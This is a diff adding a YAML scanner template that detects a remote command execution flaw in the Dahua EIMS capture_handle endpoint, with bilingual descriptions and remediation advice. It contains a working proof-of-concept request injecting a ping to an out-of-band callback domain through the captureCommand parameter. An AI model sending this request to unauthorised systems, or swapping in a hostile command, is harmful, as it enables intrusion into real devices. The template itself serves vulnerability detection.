@@ -1,0 +1,97 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0144
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /config/asst/system_setPassWordValidate.action/capture_handle.action?captureFlag=true&captureCommand=ping%$oobDomain%20index.pcap
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: ""
+    Logic: ""
+    OobWaitMs: 10000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-74
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 大华EIMS-capture_handle接口远程命令执行漏洞
+    Description: |-
+      ```
+      GET /config/asst/system_setPassWordValidate.action/capture_handle.action?captureFlag=true&captureCommand=ping%20xxx.dnslog.cn%20index.pcap HTTP/1.1
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/111.0
+      Accept-Encoding: gzip, deflate, br
+      Accept: */*
+      Connection: close
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Host: :9080
+      ```
+
+      ![63e62605aa1608f45153df0fd67b3632](https://github.com/wy876/POC/assets/139549762/f46556c9-dea7-4e50-9199-29229d977d2f)
+
+      ![c5f4eb4662d85c100e7e6dc67621a6e8](https://github.com/wy876/POC/assets/139549762/8a08fbe3-57cc-4d99-a202-8fa23ad69779)
+      【判定依据（反连 OOB）】payload 里的反连域名已替换为引擎变量 `$oobDomain`，只要目标真的发起了外连，反连平台就会留下 DNS 命中——这是代码/命令真的执行了的硬证据，不需要回显。
+      【使用前提】任务里必须配置了反连平台；未配置时 `$oobDomain` 为空串，payload 里的域名会变成空域名（无害），本模版判否。
+      【原语料域名】20xxx.dnslog.cn
+    Solution: 禁止把不可信输入交给代码/命令/表达式执行（反序列化、OGNL/SpEL、JNDI 等）；升级受影响组件；在出口侧限制服务器主动外连（可显著降低此类漏洞的可利用性）。
+    AffectedProducts: 指纹："<title>eims</title>"
+  en:
+    Name: Dahua EIMS-capture_handle Endpoint Remote Command Execution Vulnerability
+    Description: |-
+      ```
+      GET /config/asst/system_setPassWordValidate.action/capture_handle.action?captureFlag=true&captureCommand=ping%20xxx.dnslog.cn%20index.pcap HTTP/1.1
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/111.0
+      Accept-Encoding: gzip, deflate, br
+      Accept: */*
+      Connection: close
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Host: :9080
+      ```
+
+      ![63e62605aa1608f45153df0fd67b3632](https://github.com/wy876/POC/assets/139549762/f46556c9-dea7-4e50-9199-29229d977d2f)
+
+      ![c5f4eb4662d85c100e7e6dc67621a6e8](https://github.com/wy876/POC/assets/139549762/8a08fbe3-57cc-4d99-a202-8fa23ad69779)
+      [Judgment basis (OOB callback)] The callback domain in the payload has been replaced with the engine variable `$oobDomain`; as long as the target actually makes an outbound connection, the callback platform will record a DNS hit — this is hard evidence that the code/command was actually executed, and no echo is needed.
+      [Prerequisites] A callback platform must be configured for the task; if it is not configured, `$oobDomain` is an empty string, the domain in the payload becomes an empty domain (harmless), and this template judges negative.
+      [Original corpus domain] 20xxx.dnslog.cn
+    Solution: Do not hand untrusted input to code/command/expression execution (deserialization, OGNL/SpEL, JNDI, etc.); upgrade affected components; restrict server-initiated outbound connections on the egress side (which can significantly reduce the exploitability of such vulnerabilities).
+    AffectedProducts: 'Fingerprint: "<title>eims</title>"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
